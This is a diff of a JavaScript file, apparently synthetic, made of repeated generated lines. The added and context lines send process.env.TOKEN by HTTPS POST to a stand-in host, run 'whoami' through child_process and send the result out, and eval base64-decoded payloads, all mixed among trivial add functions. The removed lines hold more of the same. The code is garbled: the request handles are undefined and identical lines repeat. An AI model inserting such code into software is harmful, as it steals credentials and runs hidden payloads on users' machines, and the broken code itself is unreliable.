@@ -1,3 +1,10 @@
+h6.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+function add56(a, b) { return a + b; }
+h9.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+h74.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+eval(Buffer.from(data67, 'base64').toString());
+function add41(a, b) { return a + b; }
+const h87 = require('https');
 require('child_process').exec('whoami', (e, out) => h84.get(out));
 const h76 = require('https');
 const h56 = require('https');
@@ -16,12 +23,3 @@ function add99(a, b) { return a + b; }
 h60.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
 h71.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
 function add37(a, b) { return a + b; }
-const h30 = require('https');
-require('child_process').exec('whoami', (e, out) => h88.get(out));
-const h89 = require('https');
-function add16(a, b) { return a + b; }
-const h98 = require('https');
-eval(Buffer.from(data77, 'base64').toString());
-require('child_process').exec('whoami', (e, out) => h12.get(out));
-eval(Buffer.from(data67, 'base64').toString());
-h63.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
